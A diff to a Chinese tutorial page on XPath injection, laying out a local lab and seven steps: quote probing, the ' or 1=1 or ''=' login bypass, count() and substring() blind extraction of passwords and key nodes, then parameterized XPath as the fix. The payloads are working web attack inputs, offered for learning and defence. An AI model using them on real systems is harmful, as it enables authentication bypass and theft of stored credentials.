@@ -1,35 +1,198 @@
-Xpath注入
-================================
+XPath 注入
+========================================
 
-Xpath定义
---------------------------------
-XPath注入攻击是指利用XPath解析器的松散输入和容错特性，能够在 URL、表单或其它信息上附带恶意的XPath 查询代码，以获得权限信息的访问权并更改这些信息。XPath注入攻击是针对Web服务应用新的攻击方法，它允许攻击者在事先不知道XPath查询相关知识的情况下，通过XPath查询得到一个XML文档的完整内容。
+本节导学
+----------------------------------------
+- 学完能做到：判断一个登录或查询接口是否把输入拼进了 XPath，并用 ``or 1=1``、``count()``、``substring()`` 三步把 XML 文档的内容逐层读出来。
+- 前置知识：XML 与 XPath 基本语法（见本节速查）、SQL 注入的布尔盲注思路（见 ``vuln/sqli``）。
+- 在真实工作中的位置：XPath 注入出现在"用 XML 当数据库"的老系统与配置驱动的应用里（Java 的 ``DocumentBuilder``、PHP 的 ``DOMXPath``、单点登录的断言校验）。工具扫描覆盖差，手工更容易出成果。
 
-Xpath注入攻击原理
---------------------------------
- XPath注入攻击主要是通过构建特殊的输入，这些输入往往是XPath语法中的一些组合，这些输入将作为参数传入Web 应用程序，通过执行XPath查询而执行入侵者想要的操作，下面以登录验证中的模块为例，说明 XPath注入攻击的实现原理。
+原理
+----------------------------------------
+应用把用户名、密码、ID 拼进一条 XPath 表达式，交给解析器在 XML 文档里查节点。
+和 SQL 注入一样，输入没有与语法分离，于是你能用引号闭合条件，再用逻辑运算让条件恒真。
 
-在Web 应用程序的登录验证程序中，一般有用户名（username）和密码（password） 两个参数，程序会通过用户所提交输入的用户名和密码来执行授权操作。若验证数据存放在XML文件中，其原理是通过查找user表中的用户名 （username）和密码（password）的结果来进行授权访问，
+类比：SQL 注入是往"查询句"里塞话；XPath 注入是往"路径表达式"里塞话。解析器只认语法，不认你的意图。
 
-例存在user.xml文件如下：
+因果链：
+
+1. 用户输入被拼进 ``//users/user[loginID/text()='INPUT' and password/text()='INPUT2']``。
+2. 输入里的单引号闭合了字符串字面量。
+3. ``or 1=1`` 让整个谓词恒真，返回文档里的第一个 ``user`` 节点。
+4. 应用只看"有没有返回节点"来判定登录成功，于是绕过成立。
+
+一句话判据：输入能否闭合引号并改变谓词真假。能改真假就能绕过，能读节点属性就能拖库。
+
+分类与判断
+----------------------------------------
+按回显情况分三类，判据是"你能否看到查询结果"：
+
+- 有回显：登录成功与否、返回的字段直接显示在页面上。判据是换 ID 后内容随之变化。
+- 布尔盲注：只返回"成功/失败"或"有/无"。判据是恒真与恒假两次请求的响应不同。
+- 时间/报错：无回显但能看到报错或耗时差异。判据是畸形输入触发解析器报错。
+
+按注入点分两类：登录表单（谓词注入）、查询参数（节点选择注入）。后者的可读范围更大，能选任意节点。
+
+前置知识速查
+----------------------------------------
+原始的 XML 文档结构，注入要围绕它构造：
+
 ::
 
     <users>
-         <user>
-             <firstname>Ben</firstname>
-             <lastname>Elmore</lastname>
-             <loginID>abc</loginID>
-             <password>test123</password>
-         </user>
-         <user>
-             <firstname>Shlomy</firstname>
-             <lastname>Gantz</lastname>
-             <loginID>xyz</loginID>
-             <password>123test</password>
-         </user>
+      <user>
+        <firstname>Ben</firstname>
+        <lastname>Elmore</lastname>
+        <loginID>abc</loginID>
+        <password>test123</password>
+      </user>
+      <user>
+        <firstname>Shlomy</firstname>
+        <lastname>Gantz</lastname>
+        <loginID>xyz</loginID>
+        <password>123test</password>
+      </user>
+    </users>
 
-则在XPath中其典型的查询语句为： ``//users/user[loginID/text()='xyz'and password/text()='123test']``
+对应的正常查询语句：
 
-但是，可以采用如下的方法实施注入攻击，绕过身份验证。如果用 户传入一个 login 和 password，例如 ``loginID = 'xyz' 和 password = '123test'`` ，则该查询语句将返回 true。但如果用户传入类似 ``' or 1=1 or ''='`` 的值，那么该查询语句也会得到 true 返回值，因为 XPath 查询语句最终会变成如下代码：``//users/user[loginID/text()=''or 1=1 or ''='' and password/text()='' or 1=1 or ''='']``
+::
 
-这个字符串会在逻辑上使查询一直返回 true 并将一直允许攻击者访问系统。攻击者可以利用 XPath 在应用程序中动态地操作 XML 文档。攻击完成登录可以再通过XPath盲入技术获取最高权限帐号和其它重要文档信息。
+    //users/user[loginID/text()='xyz' and password/text()='123test']
+
+常用的 XPath 函数，盲注时全靠它们：
+
+::
+
+    count(//user)                     节点数量
+    string-length(//user[1]/loginID)  字符串长度
+    substring(//user[1]/loginID,1,1)  取第 1 位
+    name(//*[1])                      节点名
+
+环境准备
+----------------------------------------
+搭一个用 XPath 做登录校验的小页面（PHP + DOMXPath 十行即可）：
+
+::
+
+    docker run -d --name xpath-lab -p PORT:80 php:8-apache
+    # user.xml 用上面的结构，index.php 读取 ?user= 与 ?pass= 拼进 XPath
+
+分步实操
+----------------------------------------
+Step 1：确认后端是 XPath 而不是 SQL
+~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+做什么：用一个单引号探测，看报错文本。
+
+::
+
+    ?user=abc'&pass=test123
+    应看到：类似 XPathException、Invalid expression、unterminated string 的报错
+              若报 SQL 语法错误，说明是 SQL 注入，转 ``vuln/sqli``
+
+怎么判读：报错里出现 XPath 语法特征（``Predicate`` 一类字样、方括号位置错误）即可确认。没有报错时看响应差异：正常登录失败页与异常页是否不同。
+
+Step 2：最小绕过
+~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+做什么：闭合引号并让谓词恒真。
+
+::
+
+    ?user=' or 1=1 or ''='&pass=x
+    实际拼成：
+    //users/user[loginID/text()='' or 1=1 or ''='' and password/text()='x' or 1=1 or ''='']
+
+    应看到：登录成功（应用只判断"有没有返回节点"）
+
+怎么判读：成功即成立。注意 ``and`` 的优先级高于 ``or``，所以这种写法天然让整个谓词为真，不需要知道任何账号。
+
+Step 3：确认返回的是哪个节点
+~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+做什么：绕过之后要确认拿到的是"第一个 user"，这决定后续怎么读。
+
+::
+
+    ?user=' or position()=2 or ''='&pass=x
+    应看到：以第二个 user 的身份登录（若应用回显用户名）
+
+怎么判读：能用 ``position()`` 控制节点，说明谓词完全在你的掌控中，可以进一步做节点选择。
+
+Step 4：读节点数量
+~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+做什么：盲注第一步是确定规模。
+
+::
+
+    ?user=' or count(//user)=2 or ''='&pass=x
+    应看到：条件成立时登录成功；把 2 改成 3 则失败
+
+怎么判读：逐个数字试即可得到总数。同一手法可以查 ``count(//user[1]/*)`` 得到字段数。
+
+Step 5：逐字符盲注
+~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+做什么：用 ``string-length`` 与 ``substring`` 一位一位读出内容。
+
+::
+
+    # 先测长度
+    ?user=' or string-length(//user[1]/password)=7 or ''='&pass=x
+    # 再逐位猜字符（可用 > 比较做二分）
+    ?user=' or substring(//user[1]/password,1,1)='t' or ''='&pass=x
+    ?user=' or substring(//user[1]/password,1,1)>'m' or ''='&pass=x
+    应看到：条件成立的那次返回成功，其余返回失败
+
+怎么判读：字符集大时用 ``>`` 做二分，平均 6~7 次确定一位。脚本化时把成功/失败的判据固定成响应体里的一个字符串，避免被页面差异干扰。
+
+Step 6：扩展到文档任意节点
+~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+做什么：能控制节点选择时，把读取范围扩到整份 XML，包括配置与密钥。
+
+::
+
+    ?user=' or substring(name(//*[1]),1,1)='u' or ''='&pass=x
+    ?user=' or count(//*[contains(name(),'key')])>0 or ''='&pass=x
+    应看到：能判定节点名与是否存在含 key 的节点
+
+怎么判读：判据是"节点名可枚举"。这类系统常把数据库连接串、签名密钥也放在同一份 XML 里，读到即等于拿到凭据。
+
+Step 7：防御
+~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+做什么：确认修复方式，避免只做字符过滤。
+
+::
+
+    # 正解：预编译/参数化（XPath 变量绑定），而不是删引号
+    $xpath->evaluate('//users/user[loginID/text()=$u and password/text()=$p]',
+                     null, null, [$u, $p]);
+    应看到：注入 payload 变成普通字符串，不再改变谓词
+
+验证与判读
+----------------------------------------
+成功判据：恒真 payload 让登录通过；``count()`` 与 ``substring()`` 的结果与实际文档一致；换节点位置后结论可复现。
+
+失败时先查三件事：是否真的拼进了 XPath（换个引号形态看报错）；应用是否只比对返回节点的字符串（有些实现会二次校验密码）；是否做了输入白名单（只允许字母数字时整条路走不通）。
+
+常见坑
+----------------------------------------
+- 把 XPath 注入当 SQL 注入用 ``--`` 注释。XPath 没有注释语法，闭合方式不同。
+- 忽略 ``and`` 与 ``or`` 的优先级。写错括号会让条件恒假，白试半天。
+- 盲注判据不固定。要先把"成功响应"的特征抓准，再写脚本。
+- 只测登录框。查询参数上的节点选择注入读取范围更大。
+- 认为过滤引号就安全。``''`` 与转义处理不当仍可闭合。
+
+练习
+----------------------------------------
+1. 用 ``or 1=1`` 绕过示例的登录校验，并写出拼接后的完整 XPath。
+2. 用 ``count()`` 测出文档里 user 节点数与每个 user 的字段数。
+3. 用二分法盲注读出第一个 user 的 password，记录请求次数。
+4. 综合题：目标过滤了单引号与括号，但把输入拼进了节点名（``//users/user[NAME]``）。设计一条可用的注入路径并说明判据。
+
+小结
+----------------------------------------
+XPath 注入靠"输入与语法未分离"；判类看回显；三步是恒真绕过、count 定规模、substring 逐字符读。
+
+参考链接
+----------------------------------------
+- `OWASP: XPath Injection <https://owasp.org/www-community/attacks/XPATH_Injection>`_
+- `MDN: XPath <https://developer.mozilla.org/en-US/docs/Web/XPath>`_
+- `PortSwigger: SQL injection（同源的盲注思路） <https://portswigger.net/web-security/sql-injection>`_
